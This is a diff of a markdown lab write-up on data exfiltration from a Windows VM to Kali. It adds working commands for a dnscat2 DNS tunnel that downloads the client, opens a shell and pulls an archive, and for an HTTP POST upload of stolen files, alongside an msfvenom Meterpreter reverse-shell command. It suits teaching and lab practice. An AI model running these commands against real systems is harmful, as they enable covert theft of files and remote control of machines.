@@ -174,6 +174,8 @@ C:\temp\12_system_info.txt
 1. Generate a Meterpreter payload for your Windows VM.
 ```
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=5555 -f exe > exfil.exe
+
+# open a channel to curl through
 python3 -m http.server 8000
 ```
 Curl on Windows:<br>
@@ -244,3 +246,50 @@ https://github.com/user-attachments/assets/e086b57d-f137-43eb-98a9-56611279a4f2
 
 # Task 4: Non-Standard Protocol Exfiltration
 
+## DNS
+### DNS exfiltration works by encoding file data into DNS query subdomains. The data rides inside legitimate-looking DNS traffic.
+**Install and start a dnscat server:**
+```
+git clone https://github.com/iagox86/dnscat2.git
+cd dnscat2/server
+gem install bundler
+bundle install
+ruby dnscat2.rb
+```
+* Note the secret key you receive, you will need it for the Windows VM
+
+**Open up the port 8000 channel again:**
+```
+python3 -m http.server 8000
+```
+**On Windows:**
+```
+curl.exe http://10.0.17.39:8000/dnscat2.exe -o dnscat2.exe
+.\dnscat2.exe --secret=<SECRETKEY> 10.0.17.39
+```
+**Once the connection is established:**
+```
+dnscat2> sessions
+dnscat2> session -i 1
+command (SESSION) 1> shell
+```
+**Use the shell to upload the files over the DNS tunnel:**
+```
+command (SESSION) 1> download C:\\temp\\archives\\enum_out.tar.gz /home/kali/Desktop/
+```
+## HTTP
+### Attackers use POST requests, which are built to send data from a client to a server, to upload large chunks of stolen files or compressed archives to an external C2 server.
+* There are a couple different ways to exfiltrate across HTTP, I will be using uploadserver which is python based and requires Windows' Powershell `Invoke-RestMode` command.
+
+**On Kali, download and start uploadserver:**
+```
+pip3 install uploadserver
+cd ~/Desktop
+python3 -m uploadserver 8080
+```
+
+**On Windows, POST the files using Powershell:**
+```
+Invoke-RestMethod -Uri "http://10.0.17.39:8080/upload" -Method POST -InFile "C:\temp\archives\enum_out.tar.gz" -ContentType "multipart/form-data"
+```
+**Verify on Kali that the files land in whatever directory you launched uploadserver from (Desktop):**
